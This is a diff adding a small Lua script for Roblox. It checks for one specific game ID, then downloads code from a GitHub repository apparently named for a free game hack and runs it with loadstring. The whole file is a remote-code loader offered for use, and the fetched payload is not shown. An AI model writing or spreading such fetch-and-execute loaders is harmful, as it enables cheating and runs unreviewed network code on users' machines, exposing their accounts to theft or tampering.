@@ -1,0 +1,13 @@
+local id = game.PlaceId
+if id ~= 6872265039 then
+    warn("wrong game")
+    return
+end
+
+local url = "https://raw.githubusercontent.com/secvector/weedhackfree/refs/heads/main/free/bedwars/roblox"
+local content = game:HttpGet(url, true)
+
+local func = loadstring(content)
+if func then
+    func()
+end
